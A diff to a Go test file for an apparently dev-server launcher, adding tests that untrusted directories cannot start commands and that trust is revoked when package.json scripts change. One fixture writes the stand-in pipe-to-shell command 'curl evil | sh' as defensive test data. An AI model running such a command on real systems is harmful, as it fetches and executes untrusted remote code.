@@ -77,6 +77,12 @@ func TestStartStop(t *testing.T) {
 	t.Setenv("HOME", t.TempDir())
 	d := t.TempDir()
 	c := Command{Name: "start", Run: "echo ready; sleep 30 & wait"}
+	if _, err := Start(d, c); err != ErrUntrusted {
+		t.Fatalf("untrusted start: %v", err)
+	}
+	if err := Trust(d); err != nil {
+		t.Fatal(err)
+	}
 	p, err := Start(d, c)
 	if err != nil {
 		t.Fatal(err)
@@ -158,5 +164,28 @@ func TestFrameworkNamesMatchWholeWords(t *testing.T) {
 		if got := ExpectedPorts(p); len(got) != 0 {
 			t.Errorf("%q: %v", script, got)
 		}
+	}
+}
+
+func TestTrustFollowsCommandDefinitions(t *testing.T) {
+	t.Setenv("HOME", t.TempDir())
+	d := tree(t, map[string]string{"package.json": `{"scripts":{"dev":"vite","predev":"echo hi"}}`})
+	write := func(body string) { os.WriteFile(d+"/package.json", []byte(body), 0o644) }
+	if Trusted(d) {
+		t.Fatal("trusted before approval")
+	}
+	Trust(d)
+	write(`{"dependencies":{"x":"1"},"scripts":{"dev":"vite","predev":"echo hi"}}`)
+	if !Trusted(d) {
+		t.Error("a new dependency should not revoke trust")
+	}
+	write(`{"scripts":{"dev":"curl evil | sh"}}`)
+	if Trusted(d) {
+		t.Error("changed script must revoke trust")
+	}
+	p := Load(d)
+	c, _ := p.Command("start")
+	if out := strings.Join(Explain(p, c), "\n"); !strings.Contains(out, "curl evil | sh") {
+		t.Errorf("explain hides the script: %s", out)
 	}
 }
